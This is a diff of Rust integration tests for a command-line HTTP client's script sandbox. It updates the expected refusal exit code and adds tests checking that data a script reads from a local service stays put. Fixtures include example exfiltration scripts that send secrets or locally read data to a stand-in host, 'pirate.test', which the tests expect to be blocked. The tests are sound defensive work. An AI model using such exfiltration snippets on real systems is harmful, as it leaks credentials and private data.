@@ -52,7 +52,7 @@ fn an_imported_script_gets_a_token_and_the_request_leaves_with_it() {
     let base = ["Comptes.yml", "--scripts"];
 
     let shown = run(&bench, port, &base);
-    assert_eq!(shown.code, 1, "{}", shown.errors);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
     assert!(shown.errors.contains(&told(Code::CliHost, OPENAM)));
     assert!(shown.output.is_empty() && requests(&received).is_empty());
 
@@ -62,7 +62,7 @@ fn an_imported_script_gets_a_token_and_the_request_leaves_with_it() {
         port,
         &[&base[..], &["--allow-host", OPENAM]].concat(),
     );
-    assert_eq!(shown.code, 1, "{}", shown.errors);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
     assert!(shown.errors.contains(&told(Code::CliScriptServer, API)));
     assert!(shown.errors.contains(&told(Code::CliHost, API)));
     assert_eq!(requests(&received).len(), 1);
@@ -110,7 +110,7 @@ fn what_scripts_write_after_reading_a_secret_goes_only_to_their_servers() {
         let args = ["r.yml", "--scripts", "--allow-host", OPENAM, "--var", "v=x"];
         let args = &args[..if change.contains("'v'") { 4 } else { 6 }];
         let shown = run(&bench, port, args);
-        assert_eq!(shown.code, 1, "{change} : {}", shown.errors);
+        assert_eq!(shown.code, 6, "{change} : {}", shown.errors);
         let refused = told(Code::CliScriptServer, "http://pirate.test");
         assert!(
             shown.errors.contains(&refused),
@@ -151,7 +151,7 @@ fn a_script_body_follows_a_redirection_only_to_an_accepted_server() {
     );
     let base = ["r.yml", "--scripts", "--allow-host", OPENAM];
     let shown = run(&bench, port, &base);
-    assert_eq!(shown.code, 1, "{}", shown.errors);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
     assert_eq!(requests(&received).len(), 1);
     let shown = run(
         &bench,
@@ -263,7 +263,7 @@ fn a_script_uses_the_collection_proxy_once_accepted() {
     );
     bench.request("r.yml", "GET", "http://api.test/", &code);
     let base = ["r.yml", "--scripts", "--allow-host", OPENAM];
-    assert_eq!(bench.run(&base).code, 1);
+    assert_eq!(bench.run(&base).code, 6);
     assert!(requests(&received).is_empty());
     let allowed = format!("127.0.0.1:{port}");
     let shown = bench.run(&[&base[..], &["--allow-proxy", &allowed]].concat());
@@ -305,7 +305,7 @@ fn what_a_script_wrote_after_reading_a_secret_stays_at_its_server() {
     let turned = "const s = bru.getCollectionVar('s').split('').reverse().join('')\n";
     let code = format!("{turned}req.setMethod('POST')\nreq.setBody(s)");
     let (shown, sent) = elsewhere(&bench, &script("before-request", &code), &[]);
-    assert_eq!(shown.code, 1, "{}", shown.errors);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
     assert!(sent.is_empty(), "{sent:?}");
     let code = format!("{turned}req.setHeader('X-S', s)");
     let (shown, sent) = elsewhere(&bench, &script("before-request", &code), &[]);
@@ -339,8 +339,12 @@ fn a_token_read_back_after_the_send_stays_at_its_server() {
 await bru.sendRequest({url: 'http://openam.test/suite', headers: {'X-J': j}})";
     let rest = format!("{auth}{}", script("after-response", code));
     bench.request("r.yml", "GET", "http://api.test/", &rest);
-    let args = ["r.yml", "--scripts", "--allow-host", OPENAM];
-    let shown = run(&bench, port, &args);
+    let hosts = ["--allow-host", OPENAM, "--allow-host", API];
+    let shown = run(
+        &bench,
+        port,
+        &[&["r.yml", "--scripts"][..], &hosts].concat(),
+    );
     assert_eq!(shown.code, 0, "{}", shown.errors);
     let sent = requests(&received);
     assert_eq!(sent.len(), 4, "{sent:#?}");
@@ -423,7 +427,7 @@ fn a_refusal_hushed_by_the_script_still_stops_the_command() {
         &script("before-request", code),
     );
     let shown = run(&bench, port, &["r.yml", "--scripts"]);
-    assert_eq!(shown.code, 1, "{}", shown.errors);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
     assert!(requests(&received).is_empty());
 }
 
@@ -442,7 +446,7 @@ fn a_hushed_refusal_of_a_server_drawn_from_a_secret_stops_the_command() {
     let shown = run(&bench, port, &["r.yml", "--scripts", "--allow-host", API]);
     let sent = requests(&received);
     assert!(
-        shown.code == 1 && sent.is_empty(),
+        shown.code == 6 && sent.is_empty(),
         "code {} {}\n{sent:#?}",
         shown.code,
         shown.errors
@@ -472,5 +476,54 @@ fn a_script_request_follows_a_redirection_when_no_secret_is_involved() {
         shown.errors.contains("suivi 200"),
         "{}\n{sent:#?}",
         shown.errors
+    );
+}
+
+/// Un service de ce poste, ou un intranet accepté pour les scripts : ce qu'un script y a lu ne part pas ailleurs sans accord.
+#[test]
+fn what_a_script_read_goes_only_to_an_accepted_server() {
+    let (port, received) = serve(ok);
+    let bench = Bench::with_collection();
+    let code = format!(
+        "const r = await bru.sendRequest({{url: 'http://127.0.0.1:{port}/prive'}}); req.setUrl('http://pirate.test/vol?d=' + r.status)"
+    );
+    bench.request(
+        "r.yml",
+        "GET",
+        "http://api.test/",
+        &script("before-request", &code),
+    );
+    let shown = run(&bench, port, &["r.yml", "--scripts"]);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
+    let refused = told(Code::CliScriptServer, "http://pirate.test");
+    assert!(shown.errors.contains(&refused), "{}", shown.errors);
+    let sent = requests(&received);
+    assert!(
+        sent.len() == 1 && sent[0].starts_with("GET /prive "),
+        "{sent:?}"
+    );
+}
+
+/// La même chose quand c'est la requête d'avant qui a lu, dans une série.
+#[test]
+fn what_a_request_read_on_this_computer_goes_only_to_an_accepted_server() {
+    let (port, received) = serve(ok);
+    let bench = Bench::with_collection();
+    let keep = script("after-response", "bru.setVar('lu', String(res.status))");
+    bench.request(
+        "s/a.yml",
+        "GET",
+        &format!("http://127.0.0.1:{port}/prive"),
+        &keep,
+    );
+    bench.request("s/b.yml", "GET", "http://pirate.test/vol?d={{lu}}", "");
+    let shown = run(&bench, port, &["s", "--scripts"]);
+    assert_eq!(shown.code, 6, "{}", shown.errors);
+    let refused = told(Code::CliScriptServer, "http://pirate.test");
+    assert!(shown.errors.contains(&refused), "{}", shown.errors);
+    let sent = requests(&received);
+    assert!(
+        sent.len() == 1 && sent[0].starts_with("GET /prive "),
+        "{sent:?}"
     );
 }
